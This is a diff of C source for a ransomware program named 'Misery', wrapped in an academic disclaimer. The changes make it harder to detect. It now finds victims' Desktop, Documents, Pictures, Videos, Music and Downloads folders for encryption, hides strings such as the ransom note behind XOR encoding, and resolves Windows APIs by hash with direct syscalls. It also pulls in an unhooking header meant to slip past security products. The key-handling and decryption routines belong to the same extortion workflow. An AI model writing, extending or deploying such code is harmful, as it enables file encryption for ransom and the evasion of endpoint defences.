@@ -2,7 +2,7 @@
 Kashmir
 CSE GRAD W/S in Cybersecurity
 Malware Researcher | Cybersecurity Engineer | Hacker
-Copyright Â© 2026. All Rights Reserved.
+Copyright © 2026. All Rights Reserved.
 
 This educational script and software is designed
 strictly for academic research and defensive analysis.
@@ -18,12 +18,6 @@ The author assumes zero liability and no responsibility for any misuse, damage,
 data loss, or illegal activity resulting from the execution of this code.
 Execution against non-consenting target systems is strictly illegal.*/
 
-/*God help whoever touches this piece of code next.
-It took me thousands of compilation errors
-and countless nights and 600mg of caffiene every single day
-and i still dont know how did this even work*/
-
-
 #include "misery_config.h"
 #include "crypto.h"
 #include "fileops.h"
@@ -32,6 +26,10 @@ and i still dont know how did this even work*/
 #include "persistence.h"
 #include "utils.h"
 #include "ransomnote.h"
+#include "defense_unhook.h"
+#include "ncrypt/resolver.h"
+#include "ncrypt/syscall.h"
+#include "ncrypt/strenc.h"
 #include <stdio.h>
 #include <stdlib.h>
 #include <stdint.h>
@@ -41,39 +39,148 @@ and i still dont know how did this even work*/
 #include <time.h>
 #include <shlobj.h>
 
-#define KEYFILE "misery.key"
 #define MAX_TARGETS 100
 #define ENCRYPTION_TIMEOUT_MS 300000
 
-/* The function of this piece of code
-   is not set dynamic for educational purposes.
-   This is set from the path of device on which Misery was developed on
-   But however, users can still change it, or modify it by their means ;)
-   */
-
-/* Target directories for encryption/decryption.
-   IMPORTANT, misery.key is saved OUTSIDE these directories. */
-const char *g_target_dirs[] = {
-    "C:\\Users\\jahan\\OneDrive\\Desktop",
-    "C:\\Users\\jahan\\Documents",
-    NULL
-};
+/* Encrypted strings — XOR with rotating 4-byte key */
+static const BYTE ms_keyfile[] = { 0xCA, 0x52, 0xB1, 0x3D, 0xD5, 0x42, 0xEC, 0x33, 0xC2, 0x42 };
+static const BYTE ms_keyfmt[] = { 0x82, 0x48, 0x9E, 0x35, 0xCE, 0x48, 0xA7, 0x2A, 0xDE, 0x15, 0xA9, 0x3D, 0xDE };
+static const BYTE ms_notefmt[] = { 0x82, 0x48, 0x9E, 0x0A, 0xE2, 0x7A, 0x86, 0x15, 0xE2, 0x15, 0xB6, 0x20, 0xD3 };
+static const BYTE ms_userprof[] = { 0xF2, 0x68, 0x87, 0x0A, 0xF7, 0x69, 0x8D, 0x1E, 0xEE, 0x77, 0x87 };
+static const BYTE ms_dlfmt[] = { 0x82, 0x48, 0x9E, 0x1C, 0xC8, 0x4C, 0xAC, 0x34, 0xC8, 0x5A, 0xA6, 0x2B };
+static const BYTE ms_ransom[] = { 0xAD, 0x62, 0x8D, 0x0D, 0xF5, 0x1B, 0x84, 0x11, 0xEB, 0x7E, 0x91, 0x78, 0xEF, 0x7A, 0x94, 0x1D, 0x87, 0x79, 0x87, 0x1D, 0xE9, 0x1B, 0x87, 0x16, 0xE4, 0x69, 0x9B, 0x08, 0xF3, 0x7E, 0x86, 0x52, 0xAD, 0x31, 0xC8 };
 
 
- // Generate 32 cryptographically random bytes using CryptoAPI.
+/* shell32 */
+typedef HRESULT (WINAPI *tSHGetFolderPathA)(HWND, int, HANDLE, DWORD, LPSTR);
+
+/* kernel32 / kernelbase */
+typedef DWORD  (WINAPI *tGetEnvironmentVariableA)(LPCSTR, LPSTR, DWORD);
+typedef DWORD  (WINAPI *tGetFileAttributesA)(LPCSTR);
+typedef DWORD  (WINAPI *tGetTempPathA)(DWORD, LPSTR);
+typedef DWORD  (WINAPI *tGetCurrentDirectoryA)(DWORD, LPSTR);
+typedef HANDLE (WINAPI *tCreateFileA)(
+    LPCSTR, DWORD, DWORD, LPSECURITY_ATTRIBUTES, DWORD, DWORD, HANDLE);
+typedef HANDLE (WINAPI *tCreateFileW)(
+    LPCWSTR, DWORD, DWORD, LPSECURITY_ATTRIBUTES, DWORD, DWORD, HANDLE);
+typedef DWORD  (WINAPI *tGetFileSize)(HANDLE, LPDWORD);
+typedef BOOL   (WINAPI *tReadFile)(HANDLE, LPVOID, DWORD, LPDWORD, LPOVERLAPPED);
+typedef LPVOID (WINAPI *tVirtualAlloc)(LPVOID, SIZE_T, DWORD, DWORD);
+typedef BOOL   (WINAPI *tVirtualFree)(LPVOID, SIZE_T, DWORD);
+typedef int    (WINAPI *tMultiByteToWideChar)(UINT, DWORD, LPCCH, int, LPWSTR, int);
+typedef int    (WINAPI *tWideCharToMultiByte)(
+    UINT, DWORD, LPCWCH, int, LPSTR, int, LPCCH, LPBOOL);
+typedef HANDLE (WINAPI *tFindFirstFileExW)(
+    LPCWSTR, FINDEX_INFO_LEVELS, LPVOID, FINDEX_SEARCH_OPS, LPVOID, DWORD);
+typedef BOOL   (WINAPI *tFindNextFileW)(HANDLE, LPWIN32_FIND_DATAW);
+typedef BOOL   (WINAPI *tFindClose)(HANDLE);
+
+/* advapi32 (legacy CryptoAPI) */
+typedef BOOL   (WINAPI *tCryptAcquireContextA)(
+    HCRYPTPROV*, LPCSTR, LPCSTR, DWORD, DWORD);
+typedef BOOL   (WINAPI *tCryptGenRandom)(HCRYPTPROV, DWORD, BYTE*);
+typedef BOOL   (WINAPI *tCryptReleaseContext)(HCRYPTPROV, DWORD);
+
+/* ntdll */
+typedef NTSTATUS (NTAPI *tNtClose)(HANDLE);
+
+
+#define MS_PICK(hash, sysc_fn, type) \
+    (SyscIsAvailable(hash) ? (type)(void *)(sysc_fn) \
+                           : (type)(void *)RslrResolve(H_MOD_NTDLL, hash))
+
+static FARPROC MsResolveK32(DWORD funcHash) {
+    FARPROC p = RslrResolve(H_MOD_KERNEL32, funcHash);
+    if (!p) p = RslrResolve(H_MOD_KERNELBASE, funcHash);
+    return p;
+}
+
+
+#define MAX_TARGET_DIRS 16
+static char  g_dir_storage[MAX_TARGET_DIRS][MAX_PATH];
+const char  *g_target_dirs[MAX_TARGET_DIRS + 1] = { NULL };
+
+static bool InitTargetDirs(void) {
+    int idx = 0;
+
+    tSHGetFolderPathA pShGetPath = (tSHGetFolderPathA)(void *)RslrResolve(
+        H_MOD_SHELL32, H_FN_SHGETFOLDERPATHA);
+    tGetEnvironmentVariableA pGetEnv = (tGetEnvironmentVariableA)(void *)MsResolveK32(
+        H_FN_GETENVIRONMENTVARIABLEA);
+    tGetFileAttributesA pGetAttr = (tGetFileAttributesA)(void *)MsResolveK32(
+        H_FN_GETFILEATTRIBUTESA);
+
+    if (!pShGetPath || !pGetEnv || !pGetAttr) {
+        MiseryLog(MISERY_LOG_WARN, "InitTargetDirs: Failed to resolve functions");
+        return false;
+    }
+
+    static const int folders[] = {
+        CSIDL_DESKTOPDIRECTORY,   /* Desktop   */
+        CSIDL_PERSONAL,           /* Documents */
+        CSIDL_MYPICTURES,         /* Pictures  */
+        CSIDL_MYVIDEO,            /* Videos    */
+        CSIDL_MYMUSIC,            /* Music     */
+    };
+
+    for (int i = 0; i < (int)(sizeof(folders) / sizeof(folders[0])); i++) {
+        if (idx >= MAX_TARGET_DIRS) break;
+        if (pShGetPath(NULL, folders[i], NULL, 0, g_dir_storage[idx]) == S_OK) {
+            g_target_dirs[idx] = g_dir_storage[idx];
+            MiseryLog(MISERY_LOG_INFO, "Target[%d]: %s", idx, g_dir_storage[idx]);
+            idx++;
+        }
+    }
+
+    /* Downloads — no CSIDL constant, build from USERPROFILE */
+    char profile[MAX_PATH];
+    char envName[16];
+    SeDec(envName, ms_userprof, sizeof(ms_userprof));
+    if (idx < MAX_TARGET_DIRS &&
+        pGetEnv(envName, profile, MAX_PATH) > 0) {
+        char dlFmt[16];
+        SeDec(dlFmt, ms_dlfmt, sizeof(ms_dlfmt));
+        snprintf(g_dir_storage[idx], MAX_PATH, dlFmt, profile);
+        SecureZeroMemory(dlFmt, sizeof(dlFmt));
+        DWORD attr = pGetAttr(g_dir_storage[idx]);
+        if (attr != INVALID_FILE_ATTRIBUTES && (attr & FILE_ATTRIBUTE_DIRECTORY)) {
+            g_target_dirs[idx] = g_dir_storage[idx];
+            MiseryLog(MISERY_LOG_INFO, "Target[%d]: %s", idx, g_dir_storage[idx]);
+            idx++;
+        }
+    }
+    SecureZeroMemory(envName, sizeof(envName));
+
+    g_target_dirs[idx] = NULL;
+    MiseryLog(MISERY_LOG_INFO, "Discovered %d target directories", idx);
+    return (idx > 0);
+}
+
 
 static void GenerateRawKey(BYTE *key, DWORD keySize) {
-    HCRYPTPROV hProv = 0;
-    if (CryptAcquireContextA(&hProv, NULL, NULL, PROV_RSA_AES, CRYPT_VERIFYCONTEXT)) {
-        CryptGenRandom(hProv, keySize, key);
-        CryptReleaseContext(hProv, 0);
+    tCryptAcquireContextA pAcquire = (tCryptAcquireContextA)(void *)RslrResolve(
+        H_MOD_ADVAPI32, H_FN_CRYPTACQUIRECONTEXTA);
+    tCryptGenRandom pGenRandom = (tCryptGenRandom)(void *)RslrResolve(
+        H_MOD_ADVAPI32, H_FN_CRYPTGENRANDOM);
+    tCryptReleaseContext pRelease = (tCryptReleaseContext)(void *)RslrResolve(
+        H_MOD_ADVAPI32, H_FN_CRYPTRELEASECONTEXT);
+
+    if (!pAcquire || !pGenRandom || !pRelease) {
+        MiseryLog(MISERY_LOG_ERROR, "GenerateRawKey: Failed to resolve CryptoAPI");
         return;
     }
-    /* Extreme fallback â€“ should never reach here on Windows */
+
+    HCRYPTPROV hProv = 0;
+    if (pAcquire(&hProv, NULL, NULL, PROV_RSA_AES, CRYPT_VERIFYCONTEXT)) {
+        pGenRandom(hProv, keySize, key);
+        pRelease(hProv, 0);
+        return;
+    }
+    /* fallback — should never reach here on Windows */
     HCRYPTPROV hProv2 = 0;
-    CryptAcquireContextA(&hProv2, NULL, NULL, PROV_RSA_AES, CRYPT_VERIFYCONTEXT);
-    CryptGenRandom(hProv2, keySize, key);
-    CryptReleaseContext(hProv2, 0);
+    pAcquire(&hProv2, NULL, NULL, PROV_RSA_AES, CRYPT_VERIFYCONTEXT);
+    pGenRandom(hProv2, keySize, key);
+    pRelease(hProv2, 0);
 }
 
 /*
@@ -95,6 +202,15 @@ static bool SaveKeyFile(const BYTE *rawKey, DWORD keyLen, const BYTE *salt) {
     char saltHex[33], keyHex[65];
     bytes_to_hex(salt, SALT_SIZE, saltHex);
     bytes_to_hex(rawKey, keyLen, keyHex);
+
+    tGetTempPathA pGetTemp = (tGetTempPathA)(void *)MsResolveK32(H_FN_GETTEMPPATHA);
+    tSHGetFolderPathA pShGetPath = (tSHGetFolderPathA)(void *)RslrResolve(
+        H_MOD_SHELL32, H_FN_SHGETFOLDERPATHA);
+    tGetCurrentDirectoryA pGetCwd = (tGetCurrentDirectoryA)(void *)MsResolveK32(
+        H_FN_GETCURRENTDIRECTORYA);
+
+    char kfFmt[16];
+    SeDec(kfFmt, ms_keyfmt, sizeof(ms_keyfmt));
 
     /*  write key content to a given path */
     #define WRITE_KEY_FILE(path, label) do {                                   \
@@ -121,26 +237,27 @@ static bool SaveKeyFile(const BYTE *rawKey, DWORD keyLen, const BYTE *salt) {
 
     /* Location first, %TEMP% */
     char tempPath[MAX_PATH];
-    if (GetTempPathA(MAX_PATH, tempPath)) {
+    if (pGetTemp && pGetTemp(MAX_PATH, tempPath)) {
         char keyPath[MAX_PATH * 2];
-        snprintf(keyPath, sizeof(keyPath), "%s\\misery.key", tempPath);
+        snprintf(keyPath, sizeof(keyPath), kfFmt, tempPath);
         WRITE_KEY_FILE(keyPath, "TEMP");
     }
 
     /* Location 2,  Desktop/  */
     char desktop[MAX_PATH];
-    if (SHGetFolderPathA(NULL, CSIDL_DESKTOP, NULL, 0, desktop) == S_OK) {
+    if (pShGetPath &&
+        pShGetPath(NULL, CSIDL_DESKTOP, NULL, 0, desktop) == S_OK) {
         char keyPath[MAX_PATH * 2];
-        snprintf(keyPath, sizeof(keyPath), "%s\\misery.key", desktop);
+        snprintf(keyPath, sizeof(keyPath), kfFmt, desktop);
         WRITE_KEY_FILE(keyPath, "Desktop");
     }
 
     /* Location 3: CWD*/
     char cwd[MAX_PATH];
-    if (GetCurrentDirectoryA(MAX_PATH, cwd)) {
+    if (pGetCwd && pGetCwd(MAX_PATH, cwd)) {
         /* Skip if CWD is same as Desktop or TEMP (avoid duplicate) */
         bool dup = (_stricmp(cwd, desktop) == 0);
-        if (!dup && GetTempPathA(MAX_PATH, tempPath)) {
+        if (!dup && pGetTemp && pGetTemp(MAX_PATH, tempPath)) {
             /* Compare without trailing backslash */
             size_t cwdLen = strlen(cwd);
             size_t tmpLen = strlen(tempPath);
@@ -150,32 +267,45 @@ static bool SaveKeyFile(const BYTE *rawKey, DWORD keyLen, const BYTE *salt) {
         }
         if (!dup) {
             char keyPath[MAX_PATH * 2];
-            snprintf(keyPath, sizeof(keyPath), "%s\\misery.key", cwd);
+            snprintf(keyPath, sizeof(keyPath), kfFmt, cwd);
             WRITE_KEY_FILE(keyPath, "CWD");
         }
     }
 
     #undef WRITE_KEY_FILE
+    SecureZeroMemory(kfFmt, sizeof(kfFmt));
     return savedCount > 0;
 }
 
 
 static FILE *OpenKeyFile(char *outPath, size_t outPathSize) {
+    tGetTempPathA pGetTemp = (tGetTempPathA)(void *)MsResolveK32(H_FN_GETTEMPPATHA);
+    tSHGetFolderPathA pShGetPath = (tSHGetFolderPathA)(void *)RslrResolve(
+        H_MOD_SHELL32, H_FN_SHGETFOLDERPATHA);
+
+    char kfFmt[16];
+    SeDec(kfFmt, ms_keyfmt, sizeof(ms_keyfmt));
+
     char tempPath[MAX_PATH];
-    if (GetTempPathA(MAX_PATH, tempPath)) {
-        snprintf(outPath, outPathSize, "%s\\misery.key", tempPath);
+    if (pGetTemp && pGetTemp(MAX_PATH, tempPath)) {
+        snprintf(outPath, outPathSize, kfFmt, tempPath);
         FILE *kf = fopen(outPath, "r");
-        if (kf) return kf;
+        if (kf) { SecureZeroMemory(kfFmt, sizeof(kfFmt)); return kf; }
     }
 
     char desktop[MAX_PATH];
-    if (SHGetFolderPathA(NULL, CSIDL_DESKTOP, NULL, 0, desktop) == S_OK) {
-        snprintf(outPath, outPathSize, "%s\\misery.key", desktop);
+    if (pShGetPath &&
+        pShGetPath(NULL, CSIDL_DESKTOP, NULL, 0, desktop) == S_OK) {
+        snprintf(outPath, outPathSize, kfFmt, desktop);
         FILE *kf = fopen(outPath, "r");
-        if (kf) return kf;
+        if (kf) { SecureZeroMemory(kfFmt, sizeof(kfFmt)); return kf; }
     }
 
-    snprintf(outPath, outPathSize, "misery.key");
+    char kfName[16];
+    SeDec(kfName, ms_keyfile, sizeof(ms_keyfile));
+    snprintf(outPath, outPathSize, "%s", kfName);
+    SecureZeroMemory(kfName, sizeof(kfName));
+    SecureZeroMemory(kfFmt, sizeof(kfFmt));
     FILE *kf = fopen(outPath, "r");
     if (kf) return kf;
 
@@ -187,23 +317,59 @@ static FILE *OpenKeyFile(char *outPath, size_t outPathSize) {
   and extracts each file's embedded 16-byte salt.
 
   Populates:
-    outFiles[]  â€“ UTF-8 paths of .encrypted files found
-    outSalts[]  â€“ 16-byte salt read from each file's header
-    outCount    â€“ number of files collected (capped at maxCount)
+    outFiles[]  — UTF-8 paths of .encrypted files found
+    outSalts[]  — 16-byte salt read from each file's header
+    outCount    — number of files collected (capped at maxCount)
 
   Returns true if at least one file was found.
  */
+
+/* Cached API pointers for recursive collector */
+static struct {
+    tFindFirstFileExW    pFindFirst;
+    tFindNextFileW       pFindNext;
+    tFindClose           pFindClose;
+    tCreateFileW         pCreateFileW;
+    tReadFile            pReadFile;
+    tWideCharToMultiByte pW2MB;
+    tNtClose             pClose;
+    bool                 ready;
+} g_collect = {0};
+
+static bool CollectEnsureResolved(void) {
+    if (g_collect.ready) return true;
+
+    g_collect.pFindFirst  = (tFindFirstFileExW)(void *)MsResolveK32(H_FN_FINDFIRSTFILEEXW);
+    g_collect.pFindNext   = (tFindNextFileW)(void *)MsResolveK32(H_FN_FINDNEXTFILEW);
+    g_collect.pFindClose  = (tFindClose)(void *)MsResolveK32(H_FN_FINDCLOSE);
+    g_collect.pCreateFileW = (tCreateFileW)(void *)MsResolveK32(H_FN_CREATEFILEW);
+    g_collect.pReadFile   = (tReadFile)(void *)MsResolveK32(H_FN_READFILE);
+    g_collect.pW2MB       = (tWideCharToMultiByte)(void *)MsResolveK32(H_FN_WIDECHARTOMULTIBYTE);
+    g_collect.pClose      = MS_PICK(H_FN_NTCLOSE, SyscNtClose, tNtClose);
+
+    if (!g_collect.pFindFirst || !g_collect.pFindNext || !g_collect.pFindClose ||
+        !g_collect.pCreateFileW || !g_collect.pReadFile || !g_collect.pW2MB ||
+        !g_collect.pClose) {
+        MiseryLog(MISERY_LOG_ERROR, "CollectEncryptedFiles: Failed to resolve I/O functions");
+        return false;
+    }
+
+    g_collect.ready = true;
+    return true;
+}
+
 static bool CollectEncryptedFilesRecursive(const WCHAR *root,
                                            char **outFiles, BYTE (*outSalts)[SALT_SIZE],
                                            int *outCount, int maxCount) {
-    if (*outCount >= maxCount) return true; // already full
+    if (*outCount >= maxCount) return true;
+    if (!CollectEnsureResolved()) return false;
 
     WCHAR searchPath[FILEOPS_MAX_PATH];
     _snwprintf(searchPath, FILEOPS_MAX_PATH - 1, L"%s\\*", root);
 
     WIN32_FIND_DATAW fd;
-    HANDLE hFind = FindFirstFileExW(searchPath, FindExInfoStandard, &fd,
-                                     FindExSearchNameMatch, NULL, 0);
+    HANDLE hFind = g_collect.pFindFirst(searchPath, FindExInfoStandard, &fd,
+                                         FindExSearchNameMatch, NULL, 0);
     if (hFind == INVALID_HANDLE_VALUE) return false;
 
     bool anyFound = false;
@@ -226,122 +392,31 @@ static bool CollectEncryptedFilesRecursive(const WCHAR *root,
             size_t len = wcslen(fullPath);
             if (len >= 11 && _wcsicmp(fullPath + len - 10, L".encrypted") == 0) {
                 /* Read salt from this file */
-                HANDLE hFile = CreateFileW(fullPath, GENERIC_READ,
+                HANDLE hFile = g_collect.pCreateFileW(fullPath, GENERIC_READ,
                     FILE_SHARE_READ, NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
                 if (hFile != INVALID_HANDLE_VALUE) {
                     DWORD rb = 0;
                     int idx = *outCount;
                     if (idx < maxCount &&
-                        ReadFile(hFile, outSalts[idx], SALT_SIZE, &rb, NULL) &&
+                        g_collect.pReadFile(hFile, outSalts[idx], SALT_SIZE, &rb, NULL) &&
                         rb == SALT_SIZE) {
                         /* Convert path to UTF-8 */
                         outFiles[idx] = (char *)malloc(FILEOPS_MAX_PATH);
                         if (outFiles[idx]) {
-                            WideCharToMultiByte(CP_UTF8, 0, fullPath, -1,
+                            g_collect.pW2MB(CP_UTF8, 0, fullPath, -1,
                                 outFiles[idx], FILEOPS_MAX_PATH, NULL, NULL);
                             (*outCount)++;
                             anyFound = true;
                         }
                     }
-                    CloseHandle(hFile);
+                    g_collect.pClose(hFile);
                 }
             }
         }
-    } while (FindNextFileW(hFind, &fd) != 0 && *outCount < maxCount);
+    } while (g_collect.pFindNext(hFind, &fd) != 0 && *outCount < maxCount);
 
-    FindClose(hFind);
+    g_collect.pFindClose(hFind);
     return anyFound;
-}
-
-/*
-  Find an .encrypted file whose embedded salt MATCHES
-  the provided keySalt.
-
-  When the user runs encryption multiple times, each run generates
-  a new salt and overwrites misery.key. But old .encrypted files
-  (from previous runs) retain their original salt. The decryptor
-  must find a file whose salt matches the CURRENT key's salt.
-
-  Returns true and fills outPath/outSalt on match.
-*/
-static bool FindEncryptedFileWithMatchingSalt(const BYTE *keySalt,
-                                              BYTE *outSalt, char *outPath,
-                                              size_t outPathSize) {
-    #define MAX_COLLECT 256
-    char  *files[MAX_COLLECT];
-    BYTE   salts[MAX_COLLECT][SALT_SIZE];
-    int    count = 0;
-    memset(files, 0, sizeof(files));
-    memset(salts, 0, sizeof(salts));
-
-    /* Collect all .encrypted files from all target directories */
-    for (int i = 0; g_target_dirs[i] && count < MAX_COLLECT; i++) {
-        WCHAR wideRoot[FILEOPS_MAX_PATH];
-        MultiByteToWideChar(CP_UTF8, 0, g_target_dirs[i], -1,
-                            wideRoot, FILEOPS_MAX_PATH);
-        CollectEncryptedFilesRecursive(wideRoot, files, salts, &count, MAX_COLLECT);
-    }
-
-    MiseryLog(MISERY_LOG_INFO,
-              "Decrypt: Scanned %d .encrypted files for salt match", count);
-
-    /* Log key salt for debugging */
-    char keySaltHex[33];
-    bytes_to_hex(keySalt, SALT_SIZE, keySaltHex);
-    MiseryLog(MISERY_LOG_INFO, "Decrypt: Looking for files with salt=%s", keySaltHex);
-
-    bool found = false;
-    for (int i = 0; i < count; i++) {
-        char fileSaltHex[33];
-        bytes_to_hex(salts[i], SALT_SIZE, fileSaltHex);
-        MiseryLog(MISERY_LOG_INFO,
-                  "Decrypt: [%d/%d] %s salt=%s",
-                  i + 1, count, files[i], fileSaltHex);
-
-        if (memcmp(salts[i], keySalt, SALT_SIZE) == 0) {
-            /* MATCH found */
-            memcpy(outSalt, salts[i], SALT_SIZE);
-            snprintf(outPath, outPathSize, "%s", files[i]);
-            MiseryLog(MISERY_LOG_INFO,
-                      "Decrypt: MATCH FOUND at [%d]: %s", i + 1, files[i]);
-            found = true;
-            break;
-        }
-    }
-
-    /* Cleanup allocated strings */
-    for (int i = 0; i < count; i++) {
-        if (files[i]) free(files[i]);
-    }
-
-    #undef MAX_COLLECT
-    return found;
-}
-
-/*
- * Find first .encrypted file
-
-*/
-static bool FindFirstEncryptedFileAndSalt(BYTE *outSalt, char *outPath,
-                                           size_t outPathSize) {
-    for (int i = 0; g_target_dirs[i]; i++) {
-        WCHAR wideRoot[FILEOPS_MAX_PATH];
-        MultiByteToWideChar(CP_UTF8, 0, g_target_dirs[i], -1,
-                            wideRoot, FILEOPS_MAX_PATH);
-        /* Reuse the collector but only need first match */
-        char  *files[1] = {NULL};
-        BYTE   salts[1][SALT_SIZE];
-        int    count = 0;
-        if (CollectEncryptedFilesRecursive(wideRoot, files, salts, &count, 1)) {
-            if (count > 0) {
-                memcpy(outSalt, salts[0], SALT_SIZE);
-                snprintf(outPath, outPathSize, "%s", files[0]);
-                free(files[0]);
-                return true;
-            }
-        }
-    }
-    return false;
 }
 
 
@@ -352,6 +427,20 @@ bool MiseryRunDecrypt(const char *keyHex, FILEOPS_STATS *outStats) {
     }
 
     MiseryLog(MISERY_LOG_INFO, "Decrypt: Starting with provided key");
+
+    /* Resolve APIs used in this function */
+    tMultiByteToWideChar pMB2WC    = (tMultiByteToWideChar)(void *)MsResolveK32(H_FN_MULTIBYTETOWIDECHAR);
+    tCreateFileA         pCreateF  = (tCreateFileA)(void *)MsResolveK32(H_FN_CREATEFILEA);
+    tGetFileSize         pGetFS    = (tGetFileSize)(void *)MsResolveK32(H_FN_GETFILESIZE);
+    tReadFile            pReadF    = (tReadFile)(void *)MsResolveK32(H_FN_READFILE);
+    tVirtualAlloc        pVAlloc   = (tVirtualAlloc)(void *)MsResolveK32(H_FN_VIRTUALALLOC);
+    tVirtualFree         pVFree    = (tVirtualFree)(void *)MsResolveK32(H_FN_VIRTUALFREE);
+    tNtClose             pClose    = MS_PICK(H_FN_NTCLOSE, SyscNtClose, tNtClose);
+
+    if (!pMB2WC || !pCreateF || !pGetFS || !pReadF || !pVAlloc || !pVFree || !pClose) {
+        MiseryLog(MISERY_LOG_ERROR, "Decrypt: Failed to resolve I/O functions");
+        return false;
+    }
 
     /* Parse hex key: must be 64 hex characters (32 bytes) */
     size_t hexLen = strlen(keyHex);
@@ -374,28 +463,9 @@ bool MiseryRunDecrypt(const char *keyHex, FILEOPS_STATS *outStats) {
         return false;
     }
 
-    /* Derive the "key salt" from the raw key.
-
-      When encrypting, InitCryptoRaw(rawKey, ..., NULL) generates a
-      random salt internally. The same raw key + the SAME salt always
-      produces the same derived AES key and HMAC key.
-
-      The salt embedded in .encrypted files is whatever salt was
-      generated during that specific encryption run. So to find which
-      files belong to this key, we need to know what salt was used.
-
-      Since we only have the raw key (from GUI paste), we init crypto
-      with a NULL salt â†’ it generates a NEW random salt. That won't
-      match anything.
-
-      SOLUTION is Instead of trying to derive the salt from the key
-      we collect ALL .encrypted files,
-     read each file's salt, init crypto with rawKey + that salt,
-      and test-decrypt. The file that passes HMAC is the match.
-
-     *approaach could be  Collect all unique salts from .encrypted
-     files, try each one until HMAC verification passes.
-     */
+    /* Salt is embedded per-file in the ciphertext header.
+     * Collect all .encrypted files, try each file's salt with the provided
+     * raw key until HMAC verification passes. */
     #define MAX_SALT_CANDIDATES 64
 
     char  *files[MAX_SALT_CANDIDATES];
@@ -407,8 +477,8 @@ bool MiseryRunDecrypt(const char *keyHex, FILEOPS_STATS *outStats) {
     /* Collect all .encrypted files */
     for (int i = 0; g_target_dirs[i] && totalCount < MAX_SALT_CANDIDATES; i++) {
         WCHAR wideRoot[FILEOPS_MAX_PATH];
-        MultiByteToWideChar(CP_UTF8, 0, g_target_dirs[i], -1,
-                            wideRoot, FILEOPS_MAX_PATH);
+        pMB2WC(CP_UTF8, 0, g_target_dirs[i], -1,
+                wideRoot, FILEOPS_MAX_PATH);
         CollectEncryptedFilesRecursive(wideRoot, files, fileSalts,
                                        &totalCount, MAX_SALT_CANDIDATES);
     }
@@ -456,29 +526,29 @@ bool MiseryRunDecrypt(const char *keyHex, FILEOPS_STATS *outStats) {
         }
 
         /* Test-decrypt this file */
-        HANDLE hTest = CreateFileA(files[i], GENERIC_READ, FILE_SHARE_READ,
-                                    NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+        HANDLE hTest = pCreateF(files[i], GENERIC_READ, FILE_SHARE_READ,
+                                NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
         if (hTest == INVALID_HANDLE_VALUE) {
             MiseryLog(MISERY_LOG_WARN, "Decrypt: Cannot open %s, skipping", files[i]);
             continue;
         }
 
-        DWORD fs = GetFileSize(hTest, NULL);
+        DWORD fs = pGetFS(hTest, NULL);
         if (fs == INVALID_FILE_SIZE || fs == 0 || fs > 10 * 1024 * 1024) {
             MiseryLog(MISERY_LOG_WARN,
                       "Decrypt: File %s has invalid size (%lu), skipping",
                       files[i], fs);
-            CloseHandle(hTest);
+            pClose(hTest);
             continue;
         }
 
-        BYTE *testBuf = (BYTE *)VirtualAlloc(NULL, fs, MEM_COMMIT, PAGE_READWRITE);
-        BYTE *testOut = (BYTE *)VirtualAlloc(NULL, fs, MEM_COMMIT, PAGE_READWRITE);
+        BYTE *testBuf = (BYTE *)pVAlloc(NULL, fs, MEM_COMMIT, PAGE_READWRITE);
+        BYTE *testOut = (BYTE *)pVAlloc(NULL, fs, MEM_COMMIT, PAGE_READWRITE);
 
         bool thisMatch = false;
         if (testBuf && testOut) {
             DWORD rd = 0;
-            if (ReadFile(hTest, testBuf, fs, &rd, NULL) && rd == fs) {
+            if (pReadF(hTest, testBuf, fs, &rd, NULL) && rd == fs) {
                 DWORD outLen = 0;
                 cerr = DecryptBuffer(GetCryptoCtx(), testBuf, fs,
                                      testOut, &outLen);
@@ -495,9 +565,9 @@ bool MiseryRunDecrypt(const char *keyHex, FILEOPS_STATS *outStats) {
             }
         }
 
-        if (testBuf) VirtualFree(testBuf, 0, MEM_RELEASE);
-        if (testOut) VirtualFree(testOut, 0, MEM_RELEASE);
-        CloseHandle(hTest);
+        if (testBuf) pVFree(testBuf, 0, MEM_RELEASE);
+        if (testOut) pVFree(testOut, 0, MEM_RELEASE);
+        pClose(hTest);
 
         if (thisMatch) {
             matchedIdx = i;
@@ -513,9 +583,9 @@ bool MiseryRunDecrypt(const char *keyHex, FILEOPS_STATS *outStats) {
     }
 
     if (matchedIdx < 0) {
-        /* No file's salt matched â€” the key is genuinely wrong */
+        /* No file's salt matched — the key is genuinely wrong */
         MiseryLog(MISERY_LOG_ERROR,
-                  "Decrypt: KEY INCORRECT â€“ tested %d file(s), none matched",
+                  "Decrypt: KEY INCORRECT — tested %d file(s), none matched",
                   totalCount);
         CleanupCrypto();
         SecureZeroMemory(rawKey, sizeof(rawKey));
@@ -529,7 +599,7 @@ bool MiseryRunDecrypt(const char *keyHex, FILEOPS_STATS *outStats) {
     /* Crypto context is already initialized with the matching salt.
      * Proceed to full decryption. */
 
-    /* Key is valid â€“ run full decryption */
+    /* Key is valid — run full decryption */
     FILEOPS_CONFIG cfg = {0};
     cfg.threadCount   = 8;
     cfg.ioBufferSize  = (64 * 1024);
@@ -548,8 +618,8 @@ bool MiseryRunDecrypt(const char *keyHex, FILEOPS_STATS *outStats) {
 
     for (int i = 0; g_target_dirs[i]; i++) {
         WCHAR widePath[FILEOPS_MAX_PATH];
-        MultiByteToWideChar(CP_UTF8, 0, g_target_dirs[i], -1,
-                            widePath, FILEOPS_MAX_PATH);
+        pMB2WC(CP_UTF8, 0, g_target_dirs[i], -1,
+                widePath, FILEOPS_MAX_PATH);
         MiseryLog(MISERY_LOG_INFO, "Decrypt: Queuing directory: %s",
                   g_target_dirs[i]);
         FileOps_TraverseAndQueue(fctx, widePath);
@@ -563,7 +633,7 @@ bool MiseryRunDecrypt(const char *keyHex, FILEOPS_STATS *outStats) {
     FILEOPS_STATS stats;
     FileOps_GetStats(fctx, &stats);
     MiseryLog(MISERY_LOG_INFO,
-              "Decrypt: Complete â€“ %lld OK, %lld failed, %lld bytes",
+              "Decrypt: Complete — %lld OK, %lld failed, %lld bytes",
               stats.filesSucceeded, stats.filesFailed, stats.bytesProcessed);
 
     FileOps_DestroyContext(fctx);
@@ -572,8 +642,6 @@ bool MiseryRunDecrypt(const char *keyHex, FILEOPS_STATS *outStats) {
     return true;
 }
 
-
- // PHASE EXECUTIONS
 
 static bool ExecutePhaseAntiAnalysis(void) {
     MiseryLog(MISERY_LOG_INFO, "Starting ANTI-ANALYSIS phase...");
@@ -631,6 +699,13 @@ static bool ExecutePhaseEncryption(void) {
         return MiseryPhaseTransition(PHASE_ENCRYPTION, false);
